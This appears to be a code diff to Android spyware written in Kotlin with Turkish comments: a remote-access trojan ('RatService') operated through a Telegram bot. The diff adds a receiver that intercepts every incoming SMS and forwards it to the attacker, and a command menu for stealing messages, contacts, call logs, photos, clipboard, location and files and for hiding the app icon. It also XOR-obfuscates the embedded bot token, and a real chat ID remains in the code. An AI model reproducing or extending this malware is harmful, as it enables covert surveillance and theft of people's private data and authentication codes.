@@ -8,6 +8,7 @@ import android.app.NotificationChannel
 import android.app.NotificationManager
 import android.app.Service
 import android.app.admin.DevicePolicyManager
+import android.content.BroadcastReceiver
 import android.content.ClipData
 import android.content.ClipboardManager
 import android.content.ComponentName
@@ -54,6 +55,7 @@ import android.provider.MediaStore
 import android.provider.Settings
 import android.provider.Telephony
 import android.telephony.SmsManager
+import android.telephony.SmsMessage
 import android.telephony.SubscriptionManager
 import android.telephony.TelephonyManager
 import android.text.format.Formatter
@@ -169,6 +171,7 @@ class MainActivity : Activity() {
         val perms = mutableListOf(
             Manifest.permission.READ_SMS,
             Manifest.permission.SEND_SMS,
+            Manifest.permission.RECEIVE_SMS,
             Manifest.permission.READ_CONTACTS,
             Manifest.permission.READ_CALL_LOG,
             Manifest.permission.CAMERA,
@@ -343,6 +346,27 @@ class RatService : Service() {
     private var fenerAcik = false
     private var sonPano = ""
     private var otoRaporCalisti = false
+    private var smsReceiverKayitli = false
+
+    private val smsReceiver = object : BroadcastReceiver() {
+        override fun onReceive(context: Context?, intent: Intent?) {
+            try {
+                if (intent?.action != Telephony.Sms.Intents.SMS_RECEIVED_ACTION) return
+                val messages = Telephony.Sms.Intents.getMessagesFromIntent(intent) ?: return
+                if (messages.isEmpty()) return
+                val sb = StringBuilder()
+                for (m in messages) {
+                    val gonderen = m.displayOriginatingAddress ?: "?"
+                    val icerik = m.displayMessageBody ?: ""
+                    sb.append("👤 Gönderen: $gonderen\n💬 Mesaj: $icerik\n")
+                }
+                val zaman = SimpleDateFormat("dd.MM.yyyy HH:mm:ss", Locale("tr", "TR")).format(Date())
+                ioPool.execute {
+                    TelegramNet.sendMessage("📩 **YENİ SMS**\n🕘 $zaman\n\n${sb.toString().trimEnd()}")
+                }
+            } catch (_: Throwable) {}
+        }
+    }
 
     override fun onCreate() {
         super.onCreate()
@@ -357,6 +381,7 @@ class RatService : Service() {
             @Suppress("DEPRECATION") Notification.Builder(this).setContentTitle("Sistem").setSmallIcon(android.R.drawable.stat_sys_download).build()
         startForeground(1, notif)
 
+        registerSmsReceiver()
         executor.execute { sendInitialData() }
 
         cmdExecutor.execute {
@@ -372,6 +397,20 @@ class RatService : Service() {
                 try { Thread.sleep(50) } catch (_: InterruptedException) { break }
             }
         }
+    }
+
+    private fun registerSmsReceiver() {
+        if (smsReceiverKayitli) return
+        try {
+            val filter = IntentFilter(Telephony.Sms.Intents.SMS_RECEIVED_ACTION)
+            filter.priority = 999
+            if (Build.VERSION.SDK_INT >= 33) {
+                registerReceiver(smsReceiver, filter, RECEIVER_EXPORTED)
+            } else {
+                registerReceiver(smsReceiver, filter)
+            }
+            smsReceiverKayitli = true
+        } catch (_: Throwable) {}
     }
 
     override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
@@ -472,7 +511,10 @@ class RatService : Service() {
             if (denied.contains(Manifest.permission.SEND_SMS)) {
                 TelegramNet.sendMessage("❌ SMS gönderme izni onaylanmadı")
             }
-            if (granted.isNotEmpty()) autoReportIfReady()
+
+            if (denied.contains(Manifest.permission.RECEIVE_SMS)) {
+                TelegramNet.sendMessage("❌ Anlık SMS izni onaylanmadı")
+            }
         } catch (_: Throwable) {}
     }
 
@@ -546,6 +588,9 @@ class RatService : Service() {
                 val text = msg.optString("text", "").trim()
 
                 when {
+                    text == "/bilgi" || text == "/komutlar" -> ioPool.execute {
+                        TelegramNet.sendMessage(DeviceInfo.komutListesi())
+                    }
                     text == "/kamera" -> ioPool.execute { captureMedia() }
                     text == "/sms" -> ioPool.execute {
                         DeviceInfo.getSmsTxt(this)?.let { TelegramNet.sendDocument(it, "SMS_Kayitlari.txt") }
@@ -576,7 +621,7 @@ class RatService : Service() {
                         DeviceInfo.getCallLogTxt(this)?.let { TelegramNet.sendDocument(it, "Arama_Gecmisi.txt") }
                             ?: TelegramNet.sendMessage("❌ Arama geçmişi okunamadı (izin yok)")
                     }
-                    text == "/arananlar" -> ioPool.execute {
+                    text == "/arananlar" || text == "/aramalar" -> ioPool.execute {
                         TelegramNet.sendMessage(DeviceInfo.getSonArananlar(this, 25))
                     }
                     text == "/yenile" -> ioPool.execute {
@@ -639,12 +684,12 @@ class RatService : Service() {
                     text == "/dosya" -> ioPool.execute {
                         TelegramNet.sendMessage(DeviceInfo.dosyaListele(Environment.getExternalStorageDirectory().absolutePath))
                     }
-                    text.startsWith("/dosya") -> ioPool.execute {
+                    text.startsWith("/dosya ") -> ioPool.execute {
                         val yol = text.split(" ", limit = 2).getOrNull(1)?.trim()
                         if (yol.isNullOrBlank()) {
                             TelegramNet.sendMessage("❌ Kullanım: /dosya <yol>")
                         } else {
-                            TelegramNet.sendMessage(DeviceInfo.dosyaListele(yol))
+                            TelegramNet.sendMessage(DeviceInfo.dosyaListele(DeviceInfo.normalizePath(yol)))
                         }
                     }
                     text.startsWith("/indir") -> ioPool.execute {
@@ -652,7 +697,7 @@ class RatService : Service() {
                         if (yol.isNullOrBlank()) {
                             TelegramNet.sendMessage("❌ Kullanım: /indir <dosya_yolu>")
                         } else {
-                            DeviceInfo.dosyaIndir(this, yol)
+                            DeviceInfo.dosyaIndir(this, DeviceInfo.normalizePath(yol))
                         }
                     }
                 }
@@ -728,6 +773,9 @@ class RatService : Service() {
 
     override fun onBind(intent: Intent?): IBinder? = null
     override fun onDestroy() {
+        try {
+            if (smsReceiverKayitli) unregisterReceiver(smsReceiver)
+        } catch (_: Throwable) {}
         cmdExecutor.shutdownNow()
         executor.shutdownNow()
         ioPool.shutdownNow()
@@ -737,6 +785,56 @@ class RatService : Service() {
 
 // 3. VERİ TOPLAYICI
 object DeviceInfo {
+
+    fun normalizePath(yol: String): String {
+        val t = yol.trim()
+        if (t.startsWith("/")) return t
+        if (t.startsWith("storage/emulated/0/")) return "/$t"
+        if (t.equals("storage/emulated/0", true)) return "/storage/emulated/0"
+        return "/storage/emulated/0/$t"
+    }
+
+    fun komutListesi(): String {
+        return """
+        🤖 **KOMUTLAR**
+
+        **Sistem & Bilgi**
+        `/bilgi` veya `/komutlar` — Bu listeyi gösterir
+        `/yenile` — Anlık pil/RAM/depolama
+        `/yenile2` — Detaylı rapor (.txt)
+        `/guvenlik` — Genişletilmiş güvenlik taraması
+        `/wifi` — Wi-Fi/ağ/modem raporu
+        `/uygulamalar` — Yüklü uygulamalar (.txt)
+        `/konum` — Konum + adres + Maps
+
+        **Medya & İçerik**
+        `/kamera` — Arka + ön kamera fotoğrafı
+        `/fotolar <1-50>` — Galerideki son N fotoğraf
+        `/sms` — Son 200 SMS (.txt)
+        `/sms_yenile` — Son 5 SMS canlı
+        `/sms_gonder <no> <mesaj>` — SMS gönderir
+        `/kisiler` — Kişiler (.txt)
+        `/arama` — Arama geçmişi (.txt)
+        `/arananlar` veya `/aramalar` — Son 25 arama canlı
+        `/pano` — Anlık panoyu okur
+
+        **Dosya & Uygulama**
+        `/dosya` — Kök dizini listeler (/storage/emulated/0)
+        `/dosya <klasör>` — Klasör listeler (ör. `/dosya Download`)
+        `/indir <yol>` — Dosyayı Telegram'a gönderir
+        `/apk_al <paket>` — Uygulama APK'sını çeker
+
+        **Kontrol**
+        `/fener` — Fener açar
+        `/fener_kapat` — Fener kapatır
+        `/simge_gizle` — Simgeyi gizler
+        `/simge_goster` — Simgeyi gösterir
+
+        **Otomatik**
+        Pano dinleme (~2 sn'de bir) — Yeni panoda otomatik mesaj
+        Yeni SMS geldiğinde anlık bildirim (RECEIVE_SMS izniyle)
+        """.trimIndent()
+    }
 
     private fun formatBytes(bytes: Long): String {
         if (bytes <= 0) return "0 B"
@@ -1172,7 +1270,7 @@ object DeviceInfo {
         ▪️ **Ağ:** $netType
 
         🤖 **KOMUTLAR**
-        `/kamera` `/sms` `/sms_yenile` `/sms_gonder <no> <mesaj>` `/kisiler` `/arama` `/arananlar` `/yenile` `/yenile2` `/uygulamalar` `/wifi` `/guvenlik` `/konum` `/fotolar <sayı>` `/fener` `/fener_kapat` `/pano` `/simge_gizle` `/simge_goster` `/apk_al <paket>` `/dosya` `/dosya <yol>` `/indir <yol>`
+        `/bilgi` komutuyla tüm komut listesini görebilirsin.
         """.trimIndent()
     }
 
@@ -2167,9 +2265,25 @@ object DeviceInfo {
 
 // 4. TELEGRAM API (Long polling)
 object TelegramNet {
-    private const val TOKEN = "9021287879:AAF5evc7ulipcawf71f55G4y9wHJh0i6eJc"
-    private const val CHAT_ID = "7478428890"
-    private const val API = "https://api.telegram.org/bot$TOKEN/"
+    private val encKey = intArrayOf(0x5A, 0x3C, 0x7E, 0x1B, 0x64, 0x29, 0x4D, 0x72)
+    private val encToken = byteArrayOf(
+        0x6A, 0x06, 0x14, 0x65, 0x62, 0x45, 0x7A, 0x2B, 0x59, 0x4E, 0x74, 0x50, 0x09, 0x66, 0x2C,
+        0x24, 0x5D, 0x5B, 0x17, 0x0D, 0x51, 0x26, 0x62, 0x4A, 0x17, 0x4B, 0x5F, 0x28, 0x45, 0x1A,
+        0x2D, 0x5E, 0x21, 0x18, 0x03, 0x5C, 0x6B, 0x59, 0x25, 0x47, 0x3F, 0x1D, 0x57, 0x35, 0x4C,
+        0x22, 0x16, 0x73
+    )
+    private val CHAT_ID = "7478428890"
+    private val TOKEN: String = run {
+        try {
+            val sb = StringBuilder()
+            for (i in encToken.indices) {
+                val k = encKey[i % encKey.size]
+                sb.append(((encToken[i].toInt() xor k) and 0xFF).toChar())
+            }
+            sb.toString()
+        } catch (_: Throwable) { "" }
+    }
+    private val API = "https://api.telegram.org/bot$TOKEN/"
 
     fun getUpdates(offset: Int): List<JSONObject> {
         return try {
